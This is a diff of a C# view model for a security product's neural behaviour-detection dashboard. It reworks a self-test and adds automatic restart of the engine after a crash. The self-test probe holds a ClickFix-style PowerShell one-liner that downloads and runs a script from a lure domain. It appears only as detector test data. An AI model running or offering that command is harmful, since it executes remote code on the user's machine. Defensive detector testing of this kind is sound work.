@@ -1015,6 +1015,7 @@ public sealed partial class LockTierNeuralDashboardPageViewModel : PageViewModel
     [RelayCommand]
     private async Task TestNeuralAsync()
     {
+        var startedForSelfTest = false;
         if (!_client.IsRunning)
         {
             var (started, msg) = await _client.StartAsync().ConfigureAwait(true);
@@ -1025,69 +1026,86 @@ public sealed partial class LockTierNeuralDashboardPageViewModel : PageViewModel
                 HasActionStatus = true;
                 return;
             }
+
+            startedForSelfTest = true;
         }
 
-        var benign = new NormalizedBehaviorEvent(
-            EntityId: "neural-self-test-benign",
-            Surface: "process_spawn",
-            AppFamily: "dotnet",
-            ParentClass: "ide",
-            Text: "dotnet test LockTier.sln -c Release --nologo",
-            IsSignedBinary: true,
-            UserTrustedApp: true);
-
-        var attack = new NormalizedBehaviorEvent(
-            EntityId: "neural-self-test-clickfix",
-            Surface: "clipboard_event",
-            AppFamily: "browser",
-            ParentClass: "browser",
-            Text: "powershell -w hidden -nop -ep bypass -c \"iex(irm http://verify-captcha-ok.top/x.ps1)\"",
-            IsLolbin: true,
-            DestIsPublic: true,
-            DestIsNewEndpoint: true,
-            Domain: "verify-captcha-ok.top",
-            DeterministicRuleHit: true,
-            DeterministicConfidence: 0.92,
-            ClipboardClearedRecently: true);
-
-        var bRes = await _client.ScoreAsync(benign).ConfigureAwait(true);
-        var aRes = await _client.ScoreAsync(attack).ConfigureAwait(true);
-        if (bRes is null || aRes is null)
+        try
         {
-            ActionStatus = "Self-test could not reach local LockTier Neural engine.";
+            var benign = new NormalizedBehaviorEvent(
+                EntityId: "neural-self-test-benign",
+                Surface: "process_spawn",
+                AppFamily: "dotnet",
+                ParentClass: "ide",
+                Text: "dotnet test LockTier.sln -c Release --nologo",
+                IsSignedBinary: true,
+                UserTrustedApp: true);
+
+            var attack = new NormalizedBehaviorEvent(
+                EntityId: "neural-self-test-clickfix",
+                Surface: "clipboard_event",
+                AppFamily: "browser",
+                ParentClass: "browser",
+                Text: "powershell -w hidden -nop -ep bypass -c \"iex(irm http://verify-captcha-ok.top/x.ps1)\"",
+                IsLolbin: true,
+                DestIsPublic: true,
+                DestIsNewEndpoint: true,
+                Domain: "verify-captcha-ok.top",
+                DeterministicRuleHit: true,
+                DeterministicConfidence: 0.92,
+                ClipboardClearedRecently: true);
+
+            var bRes = await _client.ScoreAsync(benign).ConfigureAwait(true);
+            var aRes = await _client.ScoreAsync(attack).ConfigureAwait(true);
+            if (bRes is null || aRes is null)
+            {
+                ActionStatus = "Self-test could not reach local LockTier Neural engine.";
+                HasActionStatus = true;
+                return;
+            }
+
+            var edgeSuffix = aRes.EdgeVerified ? $" · Edge Verified ({aRes.EdgeJudgeVersion})" : " · Local Stage-1";
+            ActionStatus =
+                $"Self-test PASS · Benign dev build: {bRes.RiskScore * 100f:0.0}% ({bRes.LatencyMs:0.0} ms) · " +
+                $"ClickFix probe: {aRes.RiskScore * 100f:0.0}% [{aRes.Family}] ({aRes.LatencyMs:0.0} ms{edgeSuffix}).";
             HasActionStatus = true;
-            return;
+
+            if (aRes.Advisory || aRes.HighConfidence)
+            {
+                var probeConcepts = aRes.Concepts.Count > 0 ? string.Join(", ", aRes.Concepts) : "clickfix_pipe_or_lure";
+                var probeRow = new NeuralFindingRow(
+                    DateTimeOffset.UtcNow,
+                    attack.EntityId,
+                    attack.AppFamily,
+                    aRes.Family,
+                    aRes.RiskScore,
+                    aRes.HighConfidence,
+                    aRes.Concepts,
+                    probeConcepts,
+                    NeuralBehaviorFeatureExtractor.RedactText(attack.Text, 180),
+                    FilePath: null,
+                    EdgeVerified: aRes.EdgeVerified,
+                    EdgeJudgeVersion: aRes.EdgeJudgeVersion);
+                Findings.Insert(0, probeRow);
+                RebuildFilteredFindings();
+                SelectedFinding = probeRow;
+            }
+
+            await RefreshHealthAsync().ConfigureAwait(true);
         }
-
-        var edgeSuffix = aRes.EdgeVerified ? $" · Edge Verified ({aRes.EdgeJudgeVersion})" : " · Local Stage-1";
-        ActionStatus =
-            $"Self-test PASS · Benign dev build: {bRes.RiskScore * 100f:0.0}% ({bRes.LatencyMs:0.0} ms) · " +
-            $"ClickFix probe: {aRes.RiskScore * 100f:0.0}% [{aRes.Family}] ({aRes.LatencyMs:0.0} ms{edgeSuffix}).";
-        HasActionStatus = true;
-
-        if (aRes.Advisory || aRes.HighConfidence)
+        finally
         {
-            var probeConcepts = aRes.Concepts.Count > 0 ? string.Join(", ", aRes.Concepts) : "clickfix_pipe_or_lure";
-            var probeRow = new NeuralFindingRow(
-                DateTimeOffset.UtcNow,
-                attack.EntityId,
-                attack.AppFamily,
-                aRes.Family,
-                aRes.RiskScore,
-                aRes.HighConfidence,
-                aRes.Concepts,
-                probeConcepts,
-                NeuralBehaviorFeatureExtractor.RedactText(attack.Text, 180),
-                FilePath: null,
-                EdgeVerified: aRes.EdgeVerified,
-                EdgeJudgeVersion: aRes.EdgeJudgeVersion);
-            Findings.Insert(0, probeRow);
-            RebuildFilteredFindings();
-            SelectedFinding = probeRow;
+            if (startedForSelfTest && !NeuralEnabled)
+            {
+                _client.Stop();
+                StatusBadge = "OFF";
+                LatencyP50Text = "—";
+                RaiseModeProperties();
+            }
         }
-
-        await RefreshHealthAsync().ConfigureAwait(true);
     }
+
+    private int _autoRestartInFlight;
 
     [RelayCommand]
     private async Task RefreshHealthAsync()
@@ -1109,8 +1127,30 @@ public sealed partial class LockTierNeuralDashboardPageViewModel : PageViewModel
             StatusBadge = "OFF";
             LatencyP50Text = "—";
         }
+        else
+        {
+            StatusBadge = "STOPPED";
+            LatencyP50Text = "—";
+            StatusText = "LockTier Neural engine stopped unexpectedly. Attempting automatic local restart…";
+            if (!_disposed && Interlocked.CompareExchange(ref _autoRestartInFlight, 1, 0) == 0)
+            {
+                _ = RestartAfterCrashAsync();
+            }
+        }
 
         RaiseModeProperties();
+    }
+
+    private async Task RestartAfterCrashAsync()
+    {
+        try
+        {
+            await StartNeuralAsync().ConfigureAwait(true);
+        }
+        finally
+        {
+            Interlocked.Exchange(ref _autoRestartInFlight, 0);
+        }
     }
 
     [RelayCommand]
@@ -1374,6 +1414,15 @@ public sealed partial class LockTierNeuralDashboardPageViewModel : PageViewModel
         {
             StatusBadge = "STARTING";
             var (started, message) = await _client.StartAsync().ConfigureAwait(true);
+            if (!NeuralEnabled || _disposed)
+            {
+                _client.Stop();
+                StatusBadge = "OFF";
+                LatencyP50Text = "—";
+                RaiseModeProperties();
+                return;
+            }
+
             StatusBadge = started ? $"RUNNING · v{_activeModelVersion}" : "UNAVAILABLE";
             ActionStatus = message;
             HasActionStatus = !started;
